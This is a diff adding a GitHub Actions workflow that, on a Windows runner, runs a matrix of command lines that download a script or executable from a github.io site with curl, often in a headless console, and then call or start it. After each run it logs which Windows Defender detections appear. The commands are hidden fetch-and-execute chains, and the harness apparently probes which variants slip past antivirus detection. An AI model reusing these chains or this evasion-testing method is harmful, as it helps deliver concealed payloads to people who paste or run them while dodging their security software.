@@ -1,0 +1,115 @@
+name: cmdline-test
+
+on:
+  push:
+    branches: [scan]
+  workflow_dispatch:
+
+permissions:
+  contents: write
+
+jobs:
+  t:
+    runs-on: windows-latest
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: cmdline matrix
+        shell: pwsh
+        timeout-minutes: 14
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $ProgressPreference = 'SilentlyContinue'
+          $log = New-Object System.Collections.Generic.List[string]
+          function L($s) { $log.Add([string]$s); $s | Write-Output }
+          function ThreatNames() {
+            $h = @{}
+            try { Get-MpThreat | ForEach-Object { $h[[string]$_.ThreatID] = $_.ThreatName } } catch {}
+            return $h
+          }
+          function Snap {
+            $out = @()
+            try { Get-MpThreatDetection | ForEach-Object { $out += ("{0}|{1}|{2}" -f $_.InitialDetectionTime.Ticks, $_.ThreatID, (($_.Resources | Select-Object -First 1) -join "_")) } } catch {}
+            return $out
+          }
+          function ShowNew($base, $tag) {
+            $names = ThreatNames
+            $now = Snap
+            $new = @($now | Where-Object { $base -notcontains $_ })
+            if ($new.Count -eq 0) { L ("[$tag] new detections: none") }
+            foreach ($n in $new) {
+              $p = $n -split '\|', 3
+              $nm = $names[$p[1]]; if (-not $nm) { $nm = "id=" + $p[1] }
+              L ("[$tag] NEW DETECTION: " + $nm + " | " + $p[2])
+            }
+            return ,$now
+          }
+          Add-Type -TypeDefinition @"
+          using System;
+          using System.Runtime.InteropServices;
+          public static class WinRun {
+            [StructLayout(LayoutKind.Sequential, CharSet=CharSet.Unicode)]
+            public struct STARTUPINFO {
+              public int cb; public string lpReserved; public string lpDesktop; public string lpTitle;
+              public int dwX, dwY, dwXSize, dwYSize, dwXCountChars, dwYCountChars, dwFillAttribute, dwFlags;
+              public short wShowWindow, cbReserved2; public IntPtr lpReserved2, hStdInput, hStdOutput, hStdError;
+            }
+            [StructLayout(LayoutKind.Sequential)]
+            public struct PROCESS_INFORMATION { public IntPtr hProcess, hThread; public int dwProcessId, dwThreadId; }
+            [DllImport("kernel32.dll", SetLastError=true, CharSet=CharSet.Unicode)]
+            public static extern bool CreateProcessW(string lpApplicationName, string lpCommandLine, IntPtr lpProcessAttributes, IntPtr lpThreadAttributes, bool bInheritHandles, uint dwCreationFlags, IntPtr lpEnvironment, string lpCurrentDirectory, ref STARTUPINFO si, out PROCESS_INFORMATION pi);
+            [DllImport("kernel32.dll")] public static extern uint WaitForSingleObject(IntPtr h, uint ms);
+            [DllImport("kernel32.dll")] public static extern bool CloseHandle(IntPtr h);
+            public static string Run(string cmdline, int timeoutMs) {
+              STARTUPINFO si = new STARTUPINFO(); si.cb = Marshal.SizeOf(typeof(STARTUPINFO));
+              PROCESS_INFORMATION pi;
+              bool ok = CreateProcessW(null, cmdline, IntPtr.Zero, IntPtr.Zero, false, 0, IntPtr.Zero, null, ref si, out pi);
+              if (!ok) return "CreateProcess failed: " + Marshal.GetLastWin32Error();
+              uint w = WaitForSingleObject(pi.hProcess, (uint)timeoutMs);
+              CloseHandle(pi.hThread); CloseHandle(pi.hProcess);
+              return "created pid=" + pi.dwProcessId + " wait=" + w;
+            }
+          }
+          "@
+          try { Set-MpPreference -MAPSReporting Advanced -SubmitSamplesConsent 1 -DisableRealtimeMonitoring $false -DisableBehaviorMonitoring $false -DisableBlockAtFirstSeen $false -ErrorAction Stop } catch { L ("Set-MpPreference failed: " + $_) }
+          $mp0 = Get-MpPreference
+          if ($mp0.ExclusionPath) { try { Remove-MpPreference -ExclusionPath $mp0.ExclusionPath -ErrorAction Stop } catch {} }
+          Start-Sleep -Seconds 3
+          L ("=== cmdline matrix " + (Get-Date).ToString("o") + " RTP=" + (Get-MpComputerStatus).RealTimeProtectionEnabled + " BM=" + (Get-MpComputerStatus).BehaviorMonitorEnabled + " sig=" + (Get-MpComputerStatus).AntivirusSignatureVersion + " ===")
+          $env:PHOTON_NO_STARTUP = '1'
+          $env:QUIZ_LOG = "$env:TEMP\photon_cmdtest.log"
+          $site = "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper"
+          $base = Snap
+          function TestCmd($name, $cmdline) {
+            Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+            Start-Sleep -Milliseconds 500
+            L ("=== TEST " + $name + " @ " + (Get-Date).ToString("HH:mm:ss") + " ===")
+            L ("CMD: " + $cmdline)
+            $r = [WinRun]::Run($cmdline, 90000)
+            L ("RESULT: " + $r)
+            Start-Sleep -Seconds 8
+            $script:base = ShowNew $script:base $name
+            $procs = @(Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue)
+            L ("PhotonSniper procs: " + $procs.Count)
+            $inst = "$env:LOCALAPPDATA\Programs\Photon Sniper\PhotonSniper.exe"
+            L ("installed: " + (Test-Path $inst))
+            1..3 | ForEach-Object { $instP = "$env:LOCALAPPDATA\Programs\Photon Sniper\PhotonSniper.exe"; if (Test-Path $instP) { L ("  installed size=" + (Get-Item $instP).Length) } }
+            Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+            Start-Sleep -Seconds 1
+          }
+          TestCmd "A_conhost_cmd_chain_s_txt" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_a.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_a.cmd""')
+          TestCmd "B_cmd_chain_s_txt" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_b.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_b.cmd""')
+          TestCmd "C_conhost_cmd_curl_simple" ('conhost --headless cmd /c curl -fsSL --retry 2 -o %TEMP%\pht_c.txt ' + $site + '/s.txt?v=220')
+          TestCmd "D_conhost_curl_simple" ('conhost --headless curl -fsSL --retry 2 -o %TEMP%\pht_d.txt ' + $site + '/s.txt?v=220')
+          TestCmd "E_cmd_exe_start" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_e.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%TEMP%\pht_e.exe""')
+          TestCmd "F_conhost_cmd_exe_start" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_f.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%TEMP%\pht_f.exe""')
+          TestCmd "G_cmd_curl_simple" ('cmd /c curl -fsSL --retry 2 -o %TEMP%\pht_g.txt ' + $site + '/s.txt?v=220')
+          TestCmd "H_cmd_full_install_chain" ('cmd /c "if not exist "%LOCALAPPDATA%\Programs\Photon Sniper" mkdir "%LOCALAPPDATA%\Programs\Photon Sniper" & curl -fsSL --retry 2 -o "%LOCALAPPDATA%\Programs\Photon Sniper\PhotonSniper.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%LOCALAPPDATA%\Programs\Photon Sniper\PhotonSniper.exe""')
+          L "=== end matrix ==="
+          $log | Out-File -FilePath cmdline-result.txt -Encoding utf8
+          git config user.name "scan-bot"
+          git config user.email "scan-bot@users.noreply.github.com"
+          git add cmdline-result.txt 2>&1 | Out-Null
+          git commit -m "cmdline matrix result" 2>&1 | Out-Null
+          git push origin HEAD:cmdline-results --force 2>&1 | Out-Null
